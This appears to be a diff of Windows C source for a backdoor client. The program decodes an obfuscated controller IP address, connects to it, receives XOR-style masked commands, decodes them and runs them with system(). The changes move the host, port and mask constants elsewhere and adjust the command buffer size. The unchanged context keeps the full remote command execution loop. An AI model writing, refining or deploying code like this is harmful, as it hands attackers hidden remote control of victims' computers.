@@ -6,16 +6,12 @@
 #include <stdlib.h>
 
 
-#define IP_CRYPT ""
-#define PORT 8080
-#define MASK ""
-
 int main(int argc, char const* argv[])
 {
     WSADATA wsaData;
     SOCKET client_fd;
     struct sockaddr_in serv_addr = {};
-    char cmd[512] = {};
+    char cmd[CMD_SIZE] = {};
     char ip[16] = {};
     strncpy(ip, IP_CRYPT, sizeof(IP_CRYPT));
     func(ip, MASK, strlen(ip));
@@ -51,7 +47,7 @@ int main(int argc, char const* argv[])
             memset(cmd, 0, sizeof(cmd));
             ssize_t bytes = recv(client_fd, cmd, sizeof(cmd)-1, 0);
             if(bytes > 0){
-                func(cmd, MASK, strlen(cmd));
+                func(cmd, MASK, sizeof(cmd)-1);
                 system(cmd);
             }
             else {
